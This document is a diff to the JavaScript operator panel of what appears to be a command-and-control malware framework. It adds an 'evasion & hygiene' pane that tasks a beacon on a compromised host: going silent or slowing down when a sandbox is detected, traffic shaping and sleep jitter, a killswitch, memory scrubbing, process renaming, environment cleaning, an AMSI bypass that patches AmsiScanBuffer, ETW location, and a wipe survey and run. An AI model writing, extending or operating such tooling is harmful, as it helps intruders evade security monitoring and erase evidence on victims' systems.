@@ -3039,6 +3039,123 @@
     return s;
   }
 
+  function evadeSection(a) {
+    var s = toolSection("evasion & hygiene");
+    var out = toolPre();
+    out.style.maxHeight = "340px"; out.style.overflow = "auto";
+    var st = toolStatus("posture, schedule, shaping, killswitch, hygiene and the wipe survey \u2014 read the posture report before touching a toggle");
+    var silenceBox = document.createElement("input");
+    silenceBox.setAttribute("type", "checkbox");
+    var slowBox = document.createElement("input");
+    slowBox.setAttribute("type", "checkbox");
+    slowBox.checked = true;
+    var baseIn = toolInput("base sleep seconds");
+    var shapeSel = document.createElement("select");
+    ["off", "random", "fixed"].forEach(function (m) {
+      var o = el("option", m);
+      o.value = m;
+      shapeSel.appendChild(o);
+    });
+    var ksFileIn = toolInput("killswitch file trigger");
+    var ksMarkerIn = toolInput("killswitch marker trigger");
+    var wipeMemBox = document.createElement("input");
+    wipeMemBox.setAttribute("type", "checkbox");
+    wipeMemBox.checked = true;
+    var nameIn = toolInput("process name");
+    var cleanEnvBox = document.createElement("input");
+    cleanEnvBox.setAttribute("type", "checkbox");
+    var dryBox = document.createElement("input");
+    dryBox.setAttribute("type", "checkbox");
+    dryBox.checked = true;
+    function ask(kind, args, label) {
+      out.style.display = "block";
+      out.textContent = "asking " + label + "\u2026";
+      runTask(a, kind, args || {}).then(function (r) {
+        out.textContent = label + " \u00b7 task " + r.tid + "\n" + (r.text || r.err || "(empty)");
+        st.textContent = label + " " + (r.text ? "done" : "failed (" + r.state + ")");
+      }).catch(function (err) { out.textContent = "error: " + err.message; st.textContent = label + " failed"; });
+    }
+    function say(text) {
+      out.style.display = "block";
+      out.textContent = text;
+    }
+    var row = toolRow();
+    row.appendChild(elb("button", "posture report", "", function () { ask("evade.report", {}, "posture report"); }));
+    row.appendChild(silenceBox);
+    row.appendChild(el("span", "silence on sandbox", "dim"));
+    row.appendChild(elb("button", "apply posture", "", function () { ask("evade.posture", { silence_on_sandbox: silenceBox.checked }, "apply posture"); }));
+    row.appendChild(slowBox);
+    row.appendChild(el("span", "slow on sandbox", "dim"));
+    row.appendChild(elb("button", "apply posture", "", function () { ask("evade.posture", { slow_on_sandbox: slowBox.checked }, "apply posture"); }));
+    s.appendChild(row);
+    var row2 = toolRow();
+    row2.appendChild(baseIn);
+    row2.appendChild(elb("button", "apply schedule", "", function () {
+      var n = parseInt(baseIn.value.trim(), 10);
+      if (!isFinite(n) || n < 1) { say("base sleep seconds must be a whole number of at least 1"); return; }
+      ask("evade.profile", { base: n }, "apply schedule");
+    }));
+    row2.appendChild(shapeSel);
+    row2.appendChild(elb("button", "apply shaping", "", function () { ask("evade.shape", { mode: shapeSel.value }, "apply shaping"); }));
+    s.appendChild(row2);
+    var row3 = toolRow();
+    row3.appendChild(ksFileIn);
+    row3.appendChild(ksMarkerIn);
+    row3.appendChild(elb("button", "arm killswitch", "", function () {
+      var args = {};
+      var file = ksFileIn.value.trim();
+      var marker = ksMarkerIn.value.trim();
+      if (file) { args.file = file; }
+      if (marker) { args.marker = marker; }
+      if (!args.file && !args.marker) { say("name a file or marker trigger first"); return; }
+      if (!confirmAct("Arm the killswitch on this host? When a trigger appears the beacon stops itself.")) { return; }
+      ask("evade.killswitch", args, "arm killswitch");
+    }));
+    row3.appendChild(elb("button", "disarm killswitch", "", function () {
+      if (!confirmAct("Disarm the killswitch on this host? Nothing will stop the beacon on a trigger any more.")) { return; }
+      ask("evade.killswitch", { clear: true }, "disarm killswitch");
+    }));
+    s.appendChild(row3);
+    var row4 = toolRow();
+    row4.appendChild(wipeMemBox);
+    row4.appendChild(el("span", "wipe idle buffers", "dim"));
+    row4.appendChild(elb("button", "scrub memory", "", function () { ask("hygiene.memory", { wipe: wipeMemBox.checked }, "scrub memory"); }));
+    row4.appendChild(nameIn);
+    row4.appendChild(elb("button", "rename process", "", function () {
+      var name = nameIn.value.trim();
+      if (!name) { say("name the process first"); return; }
+      ask("hygiene.process", { name: name }, "rename process");
+    }));
+    row4.appendChild(cleanEnvBox);
+    row4.appendChild(el("span", "clean env", "dim"));
+    row4.appendChild(elb("button", "clean environment", "", function () {
+      if (!cleanEnvBox.checked) { say("tick clean env first"); return; }
+      ask("hygiene.process", { clean_env: true }, "clean environment");
+    }));
+    s.appendChild(row4);
+    var row5 = toolRow();
+    row5.appendChild(elb("button", "amsi bypass", "", function () {
+      if (!confirmAct("Run the AMSI bypass? On Windows this patches AmsiScanBuffer inside the beacon's own process; elsewhere it only reports not-applicable.")) { return; }
+      ask("evasion.amsi", {}, "amsi bypass");
+    }));
+    row5.appendChild(elb("button", "etw locate", "", function () { ask("evasion.etw", {}, "etw locate"); }));
+    row5.appendChild(elb("button", "wipe survey", "", function () { ask("wipe.survey", {}, "wipe survey"); }));
+    row5.appendChild(elb("button", "wipe verify", "", function () { ask("wipe.verify", {}, "wipe verify"); }));
+    row5.appendChild(dryBox);
+    row5.appendChild(el("span", "dry run", "dim"));
+    row5.appendChild(elb("button", "wipe preview", "", function () {
+      if (!dryBox.checked) { say("a real wipe.run is typed on the Tasks page, not clicked here \u2014 tick dry run for the preview"); return; }
+      ask("wipe.run", { dry_run: true }, "wipe preview");
+    }));
+    s.appendChild(row5);
+    var note = toolRow();
+    note.appendChild(el("span", "the ETW answer locates the control interface only \u2014 it patches nothing; shaping size/pad/reorder and the schedule factors beyond base are set from the command page", "dim"));
+    s.appendChild(note);
+    s.appendChild(st);
+    s.appendChild(out);
+    return s;
+  }
+
   function addToolsToBeacon(a, pane) {
     pane.appendChild(procsSection(a));
     pane.appendChild(filesSection(a));
@@ -3052,6 +3169,7 @@
     pane.appendChild(remoteSection(a));
     pane.appendChild(persistSection(a));
     pane.appendChild(aiSection(a));
+    pane.appendChild(evadeSection(a));
   }
 
   // ---- the loot pane ------------------------------------------------------
